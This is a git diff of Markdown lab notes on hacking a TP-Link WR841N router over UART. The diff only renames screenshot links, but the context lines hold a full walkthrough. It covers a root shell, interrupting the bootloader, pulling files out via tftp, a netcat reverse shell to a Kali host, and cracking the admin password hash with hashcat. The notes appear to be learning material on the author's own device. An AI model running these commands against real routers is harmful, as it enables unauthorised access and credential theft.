@@ -63,21 +63,21 @@ Findings:
 - cross `Tx` and `Rx` wires
 > tested connections before connecting to ensure proper voltage, see [[001b-how-to-multimeter]]
 - connected adapter to computer  
-![Screenshot](images/Pasted%20image%2020250905103936.png)
+![Screenshot](images/20250905103936.png)
 - USB passthrough to VM, see [[001d-USB-passthrough]]
 - need to find name of the `device file`, so my VM can talk to it -> `ls -l /dev/serial/by-id`
 - which provided this device name `../../ttyUSB0`   
-![Screenshot](images/Pasted%20image%2020250905104042.png)
+![Screenshot](images/20250905104042.png)
 - or do: `sudo dmesg | grep ttyUSB`
 - I used the `screen` tool to connect to it by passing the baud rate
 	- `sudo screen /dev/ttyUSB0 115200`
 - *then plug in router*
 - and I see the boot up  
-![Screenshot](images/Pasted%20image%2020250905104719.png)
+![Screenshot](images/20250905104719.png)
 ## Drop into shell
 - pressed `Enter` --> *no login, shell access as root user* `echo "$USER"` results in `root`
 - checked `ls` and `pwd` and I see the root file system  
-![Screenshot](images/Pasted%20image%2020250905104815.png)
+![Screenshot](images/20250905104815.png)
 # Enum boot & kernel logs
 - press and hold `Ctrl-a` and then `[` (left square bracket) 
 	- this puts me into **copy/scrollback mode** in `screen` and I can scroll up the terminal page
@@ -96,14 +96,14 @@ Findings:
 	- They probably used the open source U-Boot, forked that (copied it over), modified that to their needs, and that's what that versioning of `Ralink Uboot Version 4.3.0.0` is.
 - `Memory map` shows only `~32MB RAM`
 	→ **very constrained device **  
-![Screenshot](images/Pasted%20image%2020250905110457.png)
-![Screenshot](images/Pasted%20image%2020250905141624.png)
+![Screenshot](images/20250905110457.png)
+![Screenshot](images/20250905141624.png)
 - further down, there is `option 3`
 	- **try interrupt U-boot: to select other boot option and/or to access commands like `tftpboot`, `printenv`, `boot`; lets you dump flash or boot your own kernel, see further down**
 - `no initrd`: simpler boot, kernel loads root filesystem directly from flash
 - `starting kernel`: that is U-boot handing over control to kernel
 - logs after that will be from the Linux kernel (not boot anymore)  
-![Screenshot](images/Pasted%20image%2020250905110544.png)
+![Screenshot](images/20250905110544.png)
 ## Kernel version and root file system (RFS) type
 - Linux version `2.6.36` built with `buildroot` (2012)
 	- `buildroot` is a common open source tool for building Linux kernels
@@ -120,10 +120,10 @@ Findings:
 	- using read-only, compressed filesystem: `SquashFS`
 	- shows initialization bin is `/sbin/init`
 	- **Knowing which partition holds root helps later when trying to dump/extract firmware**  
-![Screenshot](images/Pasted%20image%2020250905110806.png)
+![Screenshot](images/20250905110806.png)
 ## Flash chip
 - `SPI` flash chip `EN25QX64A` (8MB)   
-![Screenshot](images/Pasted%20image%2020250905140442.png)
+![Screenshot](images/20250905140442.png)
 ## Partitions and memory location of RFS
 Scroll further down
 - and I see the partitions:
@@ -135,7 +135,7 @@ Scroll further down
 			- what I might see is plaintext or base64 or XOR'd, but weaker than secure key vault
 		- **WHY? if login blocked, dumping config gets you the passwords; can reset passwords without web interface; ISPs often store provisioning info here (TR-069 ACS URL, PPPoE account, VoIP SIP creds).**
 	- `radio` = used for WiFi calibration data?  
-![Screenshot](images/Pasted%20image%2020250905111021.png)
+![Screenshot](images/20250905111021.png)
 
 **What I could do (google):**
 - If I get shell access, `cat /proc/mtd` then `dd if=/dev/mtdX of=/tmp/file` to dump partitions.
@@ -145,12 +145,12 @@ scroll further down
 - starting pid 29, ... `/etc/init.d/rcS`
 	- initialistation script, that sets up other things on the kernel -> investigate further
 	- could also possibly modify to call a backdoor etc ?  
-![Screenshot](images/Pasted%20image%2020250905111206.png)
+![Screenshot](images/20250905111206.png)
 
 then there's this:
 - `/etc/reduced_data_model.xml`
 - that looks like some sort of config file --> investigate further, main config?  
-![Screenshot](images/Pasted%20image%2020250905111612.png)
+![Screenshot](images/20250905111612.png)
 
 after that there's the router setting itself up
 - dhcp DNS, ifconfig, setup wireless, routing etc; 
@@ -158,7 +158,7 @@ after that there's the router setting itself up
 - `dropbearkey` that's the ssh running on here
 - and it shows where it writes out the key to what location: `-f /var/tmp/dropbear/dropbear_rsa_host_key`
 - this indicates that the `/var` or `/var/tmp` folder is *writable* --> good for getting up tools etc  
-![Screenshot](images/Pasted%20image%2020250905111410.png)
+![Screenshot](images/20250905111410.png)
 ## Interrupt bootloader
 I drop back into the shell (`Esc` copy mode)
 - type `reboot`, then `tpltpltpltpltpl` until I managed to interrupt the bootloader and get into a shell with some options (eg dump memory etc); the options and commands I can investigate on U-boot home: 
@@ -177,30 +177,30 @@ After checking out the boot section, I start enumerating the OS (Linux):
 ### Available binary enum
 `cd bin` and `ls`
 - I see `ps`, `netstat`, `busybox`   
-![Screenshot](images/Pasted%20image%2020250905112936.png)
+![Screenshot](images/20250905112936.png)
 - checked `busybox` to get into its help screen (version: `1.19.2`)
 	- not many binaries there (eg `netcat` is missing), but we have `tftp`  
 
-![Screenshot](images/Pasted%20image%2020250905113008.png)
+![Screenshot](images/20250905113008.png)
 ### Bring interesting files for analysis from router to VM via `tftp`
 Kali has built-in `tftp` server called `atftpd`
 - check its config to see *source/destination folder*: `nano /etc/default/atftpd`
 - folder we need to use is `/srv/tftp`  
-![Screenshot](images/Pasted%20image%2020250910125738.png)
+![Screenshot](images/20250910125738.png)
 - check out help page to see flags for `tftp` usage:  
-![Screenshot](images/Pasted%20image%2020250910125817.png)
+![Screenshot](images/20250910125817.png)
 - start the server with `sudo atftpd --daemon` (won't see anything, but it starts)  
-![Screenshot](images/Pasted%20image%2020250910130506.png)
+![Screenshot](images/20250910130506.png)
 Go to UART shell:
 - check out the `/sbin` folder; I see `init`
 	- later: analyse and revere engineer it
 - `sudo -l /sbin/init -p 192.168.0.100` (or go into `sbin` folder and do: `sudo tftp -l init -p 192.168.0.100`)
 	- that's `-l `for local file, `-p` for put, `-g` would be get file and `-r `for remote file  
 
-![Screenshot](images/Pasted%20image%2020250910130444.png)
+![Screenshot](images/20250910130444.png)
 - and if we check back in our Kali in `/srv/tftp` folder, we see it downloaded `init`
 - do `file init` to get info on the file (eg it's `LSB executable`, MIPS, etc)  
-![Screenshot](images/Pasted%20image%2020250910130329.png)
+![Screenshot](images/20250910130329.png)
 ### Bring binaries from VM to router
 Download full busybox on VM:
 - go to `busybox.net` > `download binaries`
@@ -218,39 +218,39 @@ Where to put tools
 - `ls` shows `/var`
 - could just try do `mkdir` or `chmod` on various folder and find out whether I can do that (aka writable)
 - or do `mount` to check out available file systems and it confirms `/var` as writable  
-![Screenshot](images/Pasted%20image%2020250910130634.png)
+![Screenshot](images/20250910130634.png)
 - go to `/var/tmp` create tools folder `_tools`, cd into it  
-![Screenshot](images/Pasted%20image%2020250910130726.png)
+![Screenshot](images/20250910130726.png)
 - `tftp -r busybox-mipsel -g 192.168.0.100` and it downloads it onto router
 - make it executable with `chmod 777 busybox-mipsel`   
-![Screenshot](images/Pasted%20image%2020250911093025.png)
+![Screenshot](images/20250911093025.png)
 - now if you run `busybox` it'll have all the tools available, such as `nc`
 ### Get nc shell
 the usual: listener on Kali: `nc -nvlp 444`
 on UART shell connect to it: `./busybox-mipsel nc 192.168.0.100 444 -e /bin/sh`  
-![Screenshot](images/Pasted%20image%2020250911093817.png)
+![Screenshot](images/20250911093817.png)
 - those new `busybox` commands are not mapped, so gotta spell it out `./busybox-mipsel`  
-![Screenshot](images/Pasted%20image%2020250911093737.png)
+![Screenshot](images/20250911093737.png)
 ## Enumerate `/var` and find files and passwords
 ### `grep` for `pass`
 cd into `/var` and use grep recursively to look through everything from current directory (we are in var)
 - `/var/tmp/_tools/busybox-mipsel grep -r 'pass' .`
 - if you are in UART shell, go into copy mode to paste this in (`ctrl+SHIFT+D`), I like the `nc` shell, just paste it in
 - results:   
-![Screenshot](images/Pasted%20image%2020250911095007.png)
+![Screenshot](images/20250911095007.png)
 - we have the `dropbear` passwd which is the `ssh` passwd!
 - save the passwd hash and add it to note, and also
 - on Kali VM, make a folder for our router `mkdir tp_link_wr841n` adn then `mkdir hashes` and I collect hashes here 
 	- `echo "hash" > dropbera.hash`
 #### look at `var/tmp/dropbear`
 cd into it and `ls` and cat the `dropbearpwd` file to reveal the password (same as when we grepped for it above)  
-![Screenshot](images/Pasted%20image%2020250911095359.png)
+![Screenshot](images/20250911095359.png)
 
 the host keys are not for access, they are for identifying this router, no use for us  
-![Screenshot](images/Pasted%20image%2020250911095437.png)
+![Screenshot](images/20250911095437.png)
 ### `grep` for `admin`
 - `/var/tmp/_tools/busybox-mipsel grep -r 'admin' .`  
-![Screenshot](images/Pasted%20image%2020250911095210.png)
+![Screenshot](images/20250911095210.png)
 
 great finding, not sure why the admin passwd is copied into the var folder
 - `$1` means its Unix  MD5 hash, copy it all the way including hash and add it to our hash folder on VM
@@ -260,11 +260,11 @@ cat it out
 and we also see *users*
 - dropbear
 - nobody  
-![Screenshot](images/Pasted%20image%2020250910105910.png)
+![Screenshot](images/20250910105910.png)
 ### `grep` for `root`
 I think the below are expected results and normal artifacts of UPnP services running on the router. It just confirms that UPnP is running, it is exposing device description files, files are being generated in /tmp, which is normal. But if I can find credentials or internal IPs inside those XML files, or unsafe permissions, or vulnerabilities such as unauthorised WAN access to UPnP then that would be a finding.
 -> check those files see [[#Check out the config/xml files]]  
-![Screenshot](images/Pasted%20image%2020250911095804.png)
+![Screenshot](images/20250911095804.png)
 ### `grep` for `api` or `key`
 `/var/tmp/_tools/busybox-mipsel grep -r 'api' .`
 - nothing here
@@ -272,21 +272,21 @@ I think the below are expected results and normal artifacts of UPnP services run
 grep for maybe `.com`
 we see some `.xml` files, so tells us we're using xml for config files
 -> check those files see [[#Check out the config/xml files]]  
-![Screenshot](images/Pasted%20image%2020250911100138.png)
+![Screenshot](images/20250911100138.png)
 
 this is not too interesting, but sometimes you can find some interesting subdomains etc
 ### Find config files
 - try find those config files, search for `.config` or `.xml` files etc
 `/var/tmp/_tools/busybox-mipsel find -name '*.xml`   
-![Screenshot](images/Pasted%20image%2020250911100837.png)
+![Screenshot](images/20250911100837.png)
 
 `/var/tmp/_tools/busybox-mipsel find -name '*.conf'`  
-![Screenshot](images/Pasted%20image%2020250911100753.png)
+![Screenshot](images/20250911100753.png)
 
 also search for `.txt` - nothing
 
 looked manually into `upnpd`:  
-![Screenshot](images/Pasted%20image%2020250911102357.png)
+![Screenshot](images/20250911102357.png)
 #### Check out the config/xml files
 - can't read (gibberish) the `/etc/default_config.xml` and `/etc/reduced_data_model.xml`
 	- Encrypted? Next step: find the library that references those files (it likely contains the decrypt function). See [[003b-how-to-enumerate-root-filesystem]] and [[005-reverse-decrypt-function]]
@@ -325,7 +325,7 @@ so, mode is `-m 500`
 `-a` is the attack mode: `0` is dictionary
 `hashcat -m 500 -a 0 admin.hash /usr/share/rockyou.txt `
 password is `1234`  
-![Screenshot](images/Pasted%20image%2020250911125313.png)
+![Screenshot](images/20250911125313.png)
 
 NOTE: didn't work at first, because I didn't copy the `/` at the end of the password ;)
 ## Dropbear hash
@@ -337,8 +337,8 @@ might not be able to crack it because:
 ## ps
 - `cd /var/tmp/_tools` and then `./busybox-mipsel ps`
   
-![Screenshot](images/Pasted%20image%2020250911102149.png)
-![Screenshot](images/Pasted%20image%2020250911102216.png)
+![Screenshot](images/20250911102149.png)
+![Screenshot](images/20250911102216.png)
 ### ps/netstat findings:
 - user `admin` runs everything, which is root
 	- not following least priv principle
@@ -354,9 +354,9 @@ might not be able to crack it because:
 - so nothing new, but just good to know how to do this enum
 - `./busybox-mipsel netstat -h`
 - `./busybox-mipsel netstat -aep`  
-![Screenshot](images/Pasted%20image%2020250915102830.png)
+![Screenshot](images/20250915102830.png)
 
-![Screenshot](images/Pasted%20image%2020250915102851.png)
+![Screenshot](images/20250915102851.png)
 # Prompting console messages
 - when looking at "unprompted" console log messages, (remember while in UART shell, it keeps popping up) this one repeated: 
 	- A repeated call by `[ util_execSystem ]` appears to be indicative of a log from a function in a shared object library.
